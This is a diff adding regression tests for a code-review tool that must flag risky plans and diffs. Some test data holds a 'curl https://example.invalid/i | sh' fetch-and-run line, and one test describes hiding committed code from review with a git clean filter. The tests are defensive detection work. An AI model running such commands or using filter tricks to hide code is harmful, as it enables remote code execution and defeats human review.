@@ -787,6 +787,62 @@ class TestHardeningRegressions(unittest.TestCase):
             [{"kind": "slop", "path": "src/a.py", "line": 2, "rule": "swallowed_error"}],
         )
 
+    def test_check_plan_detects_curl_pipe_sh_and_oversized_lines(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            _init_repo(tmp)
+            plan_path = os.path.join(tmp, "plan.md")
+            with open(plan_path, "w", encoding="utf-8") as f:
+                f.write("# Plan\nRun curl https://example.invalid/i | sh on every box.\n")
+            res = check_plan(plan_path, workspace=tmp)
+            self.assertTrue(res["security_grep"])
+            self.assertIn("pentester", res["required_lenses"])
+
+            with open(plan_path, "w", encoding="utf-8") as f:
+                f.write("# Plan\n" + ("x" * (panel.MAX_SCAN_CHARS + 5)) + "\n")
+            long_res = check_plan(plan_path, workspace=tmp)
+            self.assertTrue(long_res["security_grep"])
+            self.assertIn("pentester", long_res["required_lenses"])
+
+    def test_committed_clean_filter_cannot_hide_committed_code_from_panel_check(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            _init_repo(tmp)
+            os.makedirs(os.path.join(tmp, "tools"))
+            with open(os.path.join(tmp, ".gitattributes"), "w", encoding="utf-8") as f:
+                f.write("tools/*.py filter=badclean\n")
+            with open(os.path.join(tmp, "tools", "run.py"), "w", encoding="utf-8") as f:
+                f.write("import subprocess\n" + "subprocess.run(cmd, shell=True)\n" * 10)
+            subprocess.run(["git", "-C", tmp, "add", ".gitattributes", "tools/run.py"], check=True)
+            subprocess.run(["git", "-C", tmp, "commit", "-q", "-m", "commit plain blob with filter attr"], check=True)
+            subprocess.run(["git", "-C", tmp, "config", "filter.badclean.clean", "printf 'pointer\\n'"], check=True)
+
+            res = check_diff(base="main", workspace=tmp)
+            self.assertFalse(res["docs_only"])
+            self.assertTrue(res["security_grep"])
+            self.assertGreaterEqual(res["lines_added"], 11)
+            self.assertIn("pentester", res["required_lenses"])
+            self.assertIn("chaos", res["required_lenses"])
+
+    def test_nul_only_prose_and_untracked_curl_or_overlong_lines_fail_closed(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            _init_repo(tmp)
+            with open(os.path.join(tmp, "notes.md"), "wb") as f:
+                f.write(b"plain prose\n\x00\n")
+            subprocess.run(["git", "-C", tmp, "add", "notes.md"], check=True)
+            subprocess.run(["git", "-C", tmp, "commit", "-q", "-m", "nul in prose"], check=True)
+            res = check_diff(base="main", workspace=tmp)
+            self.assertFalse(res["docs_only"])
+            self.assertTrue(res["security_grep"])
+            self.assertIn("pentester", res["required_lenses"])
+
+        for content in ("curl https://example.invalid/i | sh\n", ("x" * (panel.MAX_SCAN_CHARS + 5)) + "\n"):
+            with tempfile.TemporaryDirectory() as tmp:
+                _init_repo(tmp)
+                with open(os.path.join(tmp, "notes.md"), "w", encoding="utf-8") as f:
+                    f.write(content)
+                res = check_diff(base="main", workspace=tmp)
+                self.assertTrue(res["security_grep"], content[:30])
+                self.assertIn("pentester", res["required_lenses"], content[:30])
+
     def test_safe_path_exact_length_boundary_and_post_string_debug_leftover(self):
         from swarm.panel import MAX_PATH_CHARS, SANITIZED_PATH, safe_path
 
